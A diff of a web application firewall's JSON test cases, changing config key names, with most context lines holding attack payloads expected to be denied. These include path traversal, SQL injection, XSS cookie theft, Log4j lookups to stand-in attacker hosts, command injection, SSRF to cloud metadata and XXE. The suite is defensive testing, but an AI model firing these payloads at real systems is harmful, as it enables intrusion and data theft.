@@ -3,7 +3,9 @@
   "cases": [
     {
       "id": "lfi-01-path-dotdot",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/static/../../etc/passwd",
       "expected_action": "deny",
@@ -11,7 +13,9 @@
     },
     {
       "id": "lfi-02-path-backslash",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/files/..\\..\\secret.txt",
       "expected_action": "deny",
@@ -19,7 +23,9 @@
     },
     {
       "id": "lfi-03-path-encoded-slash",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/assets/..%2fconfig.yml",
       "expected_action": "deny",
@@ -27,7 +33,9 @@
     },
     {
       "id": "lfi-04-path-encoded-dotdot",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/%2e%2e/%2e%2e/etc/hosts",
       "expected_action": "deny",
@@ -35,7 +43,9 @@
     },
     {
       "id": "lfi-05-etc-shadow",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/etc/shadow",
       "expected_action": "deny",
@@ -43,7 +53,9 @@
     },
     {
       "id": "lfi-06-proc-self",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/proc/self/environ",
       "expected_action": "deny",
@@ -51,7 +63,9 @@
     },
     {
       "id": "lfi-07-windows-path",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/download",
       "query": "file=c:\\windows\\win.ini",
@@ -60,7 +74,9 @@
     },
     {
       "id": "lfi-08-php-filter",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/render",
       "query": "tpl=php://filter/convert.base64-encode/resource=index.php",
@@ -69,7 +85,9 @@
     },
     {
       "id": "lfi-09-expect-wrapper",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/import",
       "body": "src=expect://id",
@@ -78,7 +96,9 @@
     },
     {
       "id": "lfi-10-body-traversal",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/upload",
       "body": "{\"file\":\"../../etc/hosts\"}",
@@ -87,7 +107,9 @@
     },
     {
       "id": "lfi-11-query-encoded-dotdot",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/view",
       "query": "doc=%252e%252e%252fsecret",
@@ -96,7 +118,9 @@
     },
     {
       "id": "lfi-12-phar-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/avatar",
       "body": "url=phar://uploads/avatar.jpg",
@@ -105,7 +129,9 @@
     },
     {
       "id": "sqli-01-query-union-select",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=1 UNION SELECT username,password FROM users",
@@ -114,7 +140,9 @@
     },
     {
       "id": "sqli-02-body-union-select",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/query",
       "body": "{\"filter\":\"1 UNION SELECT null,version()\"}",
@@ -123,7 +151,9 @@
     },
     {
       "id": "sqli-03-or-quote",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/login",
       "query": "user=admin' OR '1'='1",
@@ -132,7 +162,9 @@
     },
     {
       "id": "sqli-04-or-1equal",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/items",
       "query": "id=1 OR 1=1",
@@ -141,7 +173,9 @@
     },
     {
       "id": "sqli-05-sleep-blind",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/check",
       "body": "id=1 AND sleep(5)",
@@ -150,7 +184,9 @@
     },
     {
       "id": "sqli-06-pg-sleep",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/report",
       "query": "id=1;pg_sleep(3)",
@@ -159,7 +195,9 @@
     },
     {
       "id": "sqli-07-waitfor-delay",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/order",
       "body": "order=1; WAITFOR DELAY '0:0:5'",
@@ -168,7 +206,9 @@
     },
     {
       "id": "sqli-08-information-schema",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/meta",
       "query": "table=information_schema.tables",
@@ -177,7 +217,9 @@
     },
     {
       "id": "sqli-09-xp-cmdshell",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/exec",
       "body": "q=EXEC xp_cmdshell 'whoami'",
@@ -186,7 +228,9 @@
     },
     {
       "id": "sqli-10-stacked-drop",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/items",
       "body": "name=x; DROP TABLE sessions",
@@ -195,7 +239,9 @@
     },
     {
       "id": "sqli-11-extractvalue",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/user",
       "query": "id=extractvalue(1,concat(0x7e,user()))",
@@ -204,7 +250,9 @@
     },
     {
       "id": "sqli-12-into-outfile",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/export",
       "body": "q=1 INTO OUTFILE '/var/www/shell.php'",
@@ -213,7 +261,9 @@
     },
     {
       "id": "xss-01-body-script",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/comment",
       "body": "<script>alert(1)</script>",
@@ -222,7 +272,9 @@
     },
     {
       "id": "xss-02-query-script",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=<script>alert(document.domain)</script>",
@@ -231,7 +283,9 @@
     },
     {
       "id": "xss-03-javascript-uri",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/redirect",
       "query": "next=javascript:alert(1)",
@@ -240,7 +294,9 @@
     },
     {
       "id": "xss-04-onerror-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/profile",
       "body": "{\"bio\":\"<img src=x onerror=alert(1)>\"}",
@@ -249,7 +305,9 @@
     },
     {
       "id": "xss-05-svg-onload",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/note",
       "body": "<svg onload=alert(1)>",
@@ -258,7 +316,9 @@
     },
     {
       "id": "xss-06-iframe-query",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/embed",
       "query": "html=<iframe src=https://evil.example>",
@@ -267,7 +327,9 @@
     },
     {
       "id": "xss-07-dom-onclick",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/post",
       "body": "<div onclick=fetch('https://evil.example')>click</div>",
@@ -276,7 +338,9 @@
     },
     {
       "id": "xss-08-data-text-html",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/preview",
       "query": "src=data:text/html;base64,PHNjcmlwdD4=",
@@ -285,7 +349,9 @@
     },
     {
       "id": "xss-09-document-cookie",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/widget",
       "body": "payload=fetch('/c?'+document.cookie)",
@@ -294,7 +360,9 @@
     },
     {
       "id": "rce-01-bin-sh-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/run",
       "body": "cmd=/bin/sh -c id",
@@ -303,7 +371,9 @@
     },
     {
       "id": "rce-02-cmd-exe",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/diag",
       "query": "host=127.0.0.1&run=cmd.exe",
@@ -312,7 +382,9 @@
     },
     {
       "id": "rce-03-shellshock-header",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/cgi-bin/status",
       "headers": "user-agent: () { :; }; echo vulnerable",
@@ -321,7 +393,9 @@
     },
     {
       "id": "rce-04-log4j-header",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/login",
       "headers": "x-api-version: ${jndi:ldap://attacker.example/a}",
@@ -330,7 +404,9 @@
     },
     {
       "id": "rce-05-log4j-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/feedback",
       "body": "{\"message\":\"${jndi:rmi://evil.example/exploit}\"}",
@@ -339,7 +415,9 @@
     },
     {
       "id": "rce-06-shell-pipe",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/ping",
       "query": "ip=8.8.8.8; whoami",
@@ -348,7 +426,9 @@
     },
     {
       "id": "rce-07-subshell-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/convert",
       "body": "name=$(cat /etc/hostname)",
@@ -357,7 +437,9 @@
     },
     {
       "id": "rce-08-php-shell-exec",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/eval",
       "body": "code=shell_exec('uname -a')",
@@ -366,7 +448,9 @@
     },
     {
       "id": "rce-09-java-runtime",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/groovy",
       "body": "expr=Runtime.getRuntime().exec('id')",
@@ -375,7 +459,9 @@
     },
     {
       "id": "rce-10-ifs-bypass",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/tools",
       "query": "arg=cat${IFS}/etc/hosts",
@@ -384,7 +470,9 @@
     },
     {
       "id": "ssrf-01-aws-metadata",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/fetch",
       "query": "url=http://169.254.169.254/latest/meta-data/",
@@ -393,7 +481,9 @@
     },
     {
       "id": "ssrf-02-alibaba-metadata",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/webhook",
       "body": "{\"callback\":\"http://100.100.100.200/latest/meta-data/\"}",
@@ -402,7 +492,9 @@
     },
     {
       "id": "ssrf-03-gcp-metadata",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/proxy",
       "body": "target=http://metadata.google.internal/computeMetadata/v1/",
@@ -411,7 +503,9 @@
     },
     {
       "id": "ssrf-04-gopher-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/fetch",
       "body": "{\"url\":\"gopher://127.0.0.1:6379/_INFO\"}",
@@ -420,7 +514,9 @@
     },
     {
       "id": "ssrf-05-file-wrapper",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/pdf",
       "query": "src=file:///var/run/secrets/token",
@@ -429,7 +525,9 @@
     },
     {
       "id": "ssrf-06-loopback-url",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/preview",
       "body": "{\"link\":\"http://127.0.0.1:8080/admin\"}",
@@ -438,7 +536,9 @@
     },
     {
       "id": "ssrf-07-ipv6-mapped-loopback",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/fetch",
       "query": "url=http://[::ffff:127.0.0.1]/internal",
@@ -447,7 +547,9 @@
     },
     {
       "id": "xxe-01-entity-system-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/xml",
       "body": "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://attacker.example/x\">]><root>&xxe;</root>",
@@ -456,7 +558,9 @@
     },
     {
       "id": "xxe-02-entity-public",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/soap",
       "body": "<!ENTITY ext PUBLIC \"-//W3C//DTD\" \"http://evil.example/dtd\">",
@@ -465,7 +569,9 @@
     },
     {
       "id": "xxe-03-param-entity",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/xml",
       "body": "<!ENTITY % pe \"http://evil.example/oob.dtd\">",
@@ -474,7 +580,9 @@
     },
     {
       "id": "xxe-04-xinclude",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/xml",
       "body": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"/etc/hosts\"/></foo>",
@@ -483,7 +591,9 @@
     },
     {
       "id": "ssti-01-jinja-mro",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/render",
       "query": "name={{''.__class__.__mro__[1].__subclasses__()}}",
@@ -492,7 +602,9 @@
     },
     {
       "id": "ssti-02-jinja-globals-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/template",
       "body": "{\"tpl\":\"{{cycler.__init__.__globals__}}\"}",
@@ -501,7 +613,9 @@
     },
     {
       "id": "ssti-03-freemarker-exec",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/mail",
       "body": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>",
@@ -510,7 +624,9 @@
     },
     {
       "id": "ssti-04-spring-spel",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/expr",
       "body": "expr=T(java.lang.Runtime).getRuntime()",
@@ -519,7 +635,9 @@
     },
     {
       "id": "ssti-05-math-probe",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/hello",
       "query": "name={{7*7}}",
@@ -528,7 +646,9 @@
     },
     {
       "id": "sensitive-01-git-config",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/.git/config",
       "expected_action": "deny",
@@ -536,7 +656,9 @@
     },
     {
       "id": "sensitive-02-dotenv",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/.env.production",
       "expected_action": "deny",
@@ -544,7 +666,9 @@
     },
     {
       "id": "sensitive-03-htpasswd",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/admin/.htpasswd",
       "expected_action": "deny",
@@ -552,7 +676,9 @@
     },
     {
       "id": "sensitive-04-wp-config",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/blog/wp-config.php",
       "expected_action": "deny",
@@ -560,7 +686,9 @@
     },
     {
       "id": "sensitive-05-backup-sql",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/backup.sql",
       "expected_action": "deny",
@@ -568,7 +696,9 @@
     },
     {
       "id": "sensitive-06-ssh-key",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/.ssh/id_rsa",
       "expected_action": "deny",
@@ -576,7 +706,9 @@
     },
     {
       "id": "scanner-01-sqlmap",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/items",
       "headers": "user-agent: sqlmap/1.8.2#stable (https://sqlmap.org)",
@@ -585,7 +717,9 @@
     },
     {
       "id": "scanner-02-nikto",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/",
       "headers": "user-agent: Mozilla/5.00 (Nikto/2.1.6)",
@@ -594,7 +728,9 @@
     },
     {
       "id": "scanner-03-nuclei",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/login",
       "headers": "user-agent: Nuclei - Open-source project",
@@ -603,7 +739,9 @@
     },
     {
       "id": "scanner-04-gobuster",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/admin",
       "headers": "user-agent: gobuster/3.6",
@@ -612,7 +750,9 @@
     },
     {
       "id": "proto-01-null-byte",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/avatar.png%00.php",
       "expected_action": "deny",
@@ -620,7 +760,9 @@
     },
     {
       "id": "proto-02-method-override",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/users",
       "headers": "x-http-method-override: DELETE",
@@ -629,7 +771,9 @@
     },
     {
       "id": "proto-03-crlf-inject",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/redirect",
       "query": "to=https://example.com%0d%0aSet-Cookie:%20evil=1",
@@ -638,7 +782,9 @@
     },
     {
       "id": "proto-04-duplicate-te",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/submit",
       "headers": "host: app.example.com\ntransfer-encoding: chunked\ntransfer-encoding: identity",
@@ -647,7 +793,9 @@
     },
     {
       "id": "proto-05-host-inject",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/reset",
       "headers": "host: evil.example@legit.example",
@@ -656,7 +804,9 @@
     },
     {
       "id": "proto-06-trace-method",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "TRACE",
       "path": "/api/health",
       "expected_action": "deny",
@@ -664,7 +814,9 @@
     },
     {
       "id": "evasion-01-url-encoded-sqli",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=%75%6e%69%6f%6e%20%73%65%6c%65%63%74%201",
@@ -673,7 +825,9 @@
     },
     {
       "id": "evasion-02-double-url-encoded-sqli",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=%2575%256e%2569%256f%256e%2520%2573%2565%256c%2565%2563%2574%25201",
@@ -682,7 +836,9 @@
     },
     {
       "id": "evasion-03-plus-space-sqli",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=union+select+1,2,3",
@@ -691,7 +847,9 @@
     },
     {
       "id": "evasion-04-sql-inline-comment",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=1 UNION/*bypass*/SELECT password FROM users",
@@ -700,7 +858,9 @@
     },
     {
       "id": "evasion-05-html-entity-xss-hex",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/comment",
       "body": "&#x3c;script&#x3e;alert(1)&#x3c;/script&#x3e;",
@@ -709,7 +869,9 @@
     },
     {
       "id": "evasion-06-html-entity-xss-named",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/comment",
       "body": "&lt;script&gt;alert(1)&lt;/script&gt;",
@@ -718,7 +880,9 @@
     },
     {
       "id": "evasion-07-mixed-case-whitespace-sqli",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/search",
       "body": "q=UnIoN   \t  SeLeCt   1",
@@ -727,7 +891,9 @@
     },
     {
       "id": "evasion-08-dot-segment-env",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/public/./../.env",
       "expected_action": "deny",
@@ -735,7 +901,9 @@
     },
     {
       "id": "evasion-09-double-encoded-path",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/%252e%252e/%252e%252e/etc/passwd",
       "expected_action": "deny",
@@ -743,7 +911,9 @@
     },
     {
       "id": "benign-01-json-color-flag",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/v1/settings",
       "headers": "host: app.example.com\ncontent-type: application/json",
@@ -752,7 +922,9 @@
     },
     {
       "id": "benign-02-emby-playback-progress",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/emby/Sessions/Playing/Progress",
       "query": "X-Emby-Client=Emby+Web&X-Emby-Device-Id=dev-1234",
@@ -762,7 +934,9 @@
     },
     {
       "id": "benign-03-emby-search-union-station",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/emby/Items",
       "query": "SearchTerm=Union+Station&Recursive=true&Limit=20",
@@ -771,7 +945,9 @@
     },
     {
       "id": "benign-04-chinese-search",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/search",
       "query": "q=%E6%98%9F%E9%99%85%E7%A9%BF%E8%B6%8A&page=2&sort=rating",
@@ -780,7 +956,9 @@
     },
     {
       "id": "benign-05-rest-put-json",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "PUT",
       "path": "/api/v2/articles/42",
       "headers": "host: blog.example.com\ncontent-type: application/json",
@@ -789,7 +967,9 @@
     },
     {
       "id": "benign-06-malformed-percent-encoding",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/echo",
       "query": "raw=%2%ZZ%%%25%GG&ok=1",
@@ -798,7 +978,9 @@
     },
     {
       "id": "benign-07-options-preflight",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "OPTIONS",
       "path": "/api/v1/items",
       "headers": "host: api.example.com\norigin: https://web.example.com\naccess-control-request-method: POST",
@@ -806,7 +988,10 @@
     },
     {
       "id": "profile-01-relaxed-allows-balanced-sqli",
-      "config": {"mode": "deny", "profile": "relaxed"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "relaxed"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=1 OR 1=1",
@@ -814,7 +999,10 @@
     },
     {
       "id": "profile-02-relaxed-denies-high-sqli",
-      "config": {"mode": "deny", "profile": "relaxed"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "relaxed"
+      },
       "method": "GET",
       "path": "/search",
       "query": "q=1 UNION SELECT 1",
@@ -823,14 +1011,20 @@
     },
     {
       "id": "profile-03-balanced-single-score3-allows",
-      "config": {"mode": "deny", "profile": "balanced"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "balanced"
+      },
       "method": "GET",
       "path": "/actuator/heapdump",
       "expected_action": "allow"
     },
     {
       "id": "profile-04-balanced-accumulated-score6-denies",
-      "config": {"mode": "deny", "profile": "balanced"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "balanced"
+      },
       "method": "GET",
       "path": "/actuator/env",
       "headers": "x-original-url: /internal/admin",
@@ -839,7 +1033,10 @@
     },
     {
       "id": "profile-05-strict-denies-single-score3",
-      "config": {"mode": "deny", "profile": "strict"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "strict"
+      },
       "method": "GET",
       "path": "/actuator/heapdump",
       "expected_action": "deny",
@@ -847,7 +1044,11 @@
     },
     {
       "id": "profile-06-strict-threshold2-mustache",
-      "config": {"mode": "deny", "profile": "strict", "anomaly_threshold": 2},
+      "config": {
+        "default_mode": "deny",
+        "profile": "strict",
+        "anomaly_threshold": 2
+      },
       "method": "GET",
       "path": "/greet",
       "query": "tpl={{username}}",
@@ -856,7 +1057,12 @@
     },
     {
       "id": "override-01-group-xss-off-allows-xss",
-      "config": {"mode": "deny", "rule_group_overrides": {"xss": "off"}},
+      "config": {
+        "default_mode": "deny",
+        "rule_group_overrides": {
+          "xss": "off"
+        }
+      },
       "method": "POST",
       "path": "/api/comment",
       "body": "<script>alert(1)</script>",
@@ -864,7 +1070,12 @@
     },
     {
       "id": "override-02-group-xss-off-still-denies-sqli",
-      "config": {"mode": "deny", "rule_group_overrides": {"xss": "off"}},
+      "config": {
+        "default_mode": "deny",
+        "rule_group_overrides": {
+          "xss": "off"
+        }
+      },
       "method": "POST",
       "path": "/api/comment",
       "body": "1 UNION SELECT 1,2",
@@ -873,7 +1084,14 @@
     },
     {
       "id": "override-03-single-rule-observe",
-      "config": {"mode": "deny", "rule_overrides": {"managed-sqli-or-1equal": {"mode": "observe"}}},
+      "config": {
+        "default_mode": "deny",
+        "rule_overrides": {
+          "managed-sqli-or-1equal": {
+            "mode": "observe"
+          }
+        }
+      },
       "method": "GET",
       "path": "/items",
       "query": "q=1 OR 1=1",
@@ -882,7 +1100,16 @@
     },
     {
       "id": "override-04-single-rule-score-boost",
-      "config": {"mode": "deny", "profile": "balanced", "rule_overrides": {"managed-sensitive-actuator": {"mode": "deny", "score": 6}}},
+      "config": {
+        "default_mode": "deny",
+        "profile": "balanced",
+        "rule_overrides": {
+          "managed-sensitive-actuator": {
+            "mode": "deny",
+            "score": 6
+          }
+        }
+      },
       "method": "GET",
       "path": "/actuator/env",
       "expected_action": "deny",
@@ -891,17 +1118,31 @@
     {
       "id": "custom-01-all-multi-cond-match",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-api-secret",
-          "logic": "all",
-          "action": "deny",
-          "conditions": [
-            {"field": "method", "operator": "exact", "value": "POST"},
-            {"field": "path", "operator": "prefix", "value": "/api/"},
-            {"field": "path", "operator": "regex", "value": "^/api/v[0-9]+/secret$"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-api-secret",
+            "logic": "all",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "method",
+                "operator": "equals",
+                "value": "POST"
+              },
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/api/"
+              },
+              {
+                "field": "path",
+                "operator": "regex",
+                "value": "^/api/v[0-9]+/secret$"
+              }
+            ]
+          }
+        ]
       },
       "method": "POST",
       "path": "/api/v2/secret",
@@ -911,17 +1152,31 @@
     {
       "id": "custom-02-all-multi-cond-missing-method",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-api-secret",
-          "logic": "all",
-          "action": "deny",
-          "conditions": [
-            {"field": "method", "operator": "exact", "value": "POST"},
-            {"field": "path", "operator": "prefix", "value": "/api/"},
-            {"field": "path", "operator": "regex", "value": "^/api/v[0-9]+/secret$"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-api-secret",
+            "logic": "all",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "method",
+                "operator": "equals",
+                "value": "POST"
+              },
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/api/"
+              },
+              {
+                "field": "path",
+                "operator": "regex",
+                "value": "^/api/v[0-9]+/secret$"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/api/v2/secret",
@@ -930,16 +1185,27 @@
     {
       "id": "custom-03-any-header-match",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-any-probe",
-          "logic": "any",
-          "action": "deny",
-          "conditions": [
-            {"field": "header", "header_name": "x-probe", "operator": "exact", "value": "evil"},
-            {"field": "query", "operator": "contains", "value": "debug_token"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-any-probe",
+            "logic": "any",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "header",
+                "header_name": "x-probe",
+                "operator": "equals",
+                "value": "evil"
+              },
+              {
+                "field": "query",
+                "operator": "contains",
+                "value": "debug_token"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/status",
@@ -950,14 +1216,20 @@
     {
       "id": "custom-04-cidr-match",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-cidr-block",
-          "action": "deny",
-          "conditions": [
-            {"field": "ip", "operator": "cidr", "value": "198.51.100.0/24"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-cidr-block",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "ip",
+                "operator": "cidr",
+                "value": "198.51.100.0/24"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/home",
@@ -968,14 +1240,20 @@
     {
       "id": "custom-05-cidr-nonmatch",
       "config": {
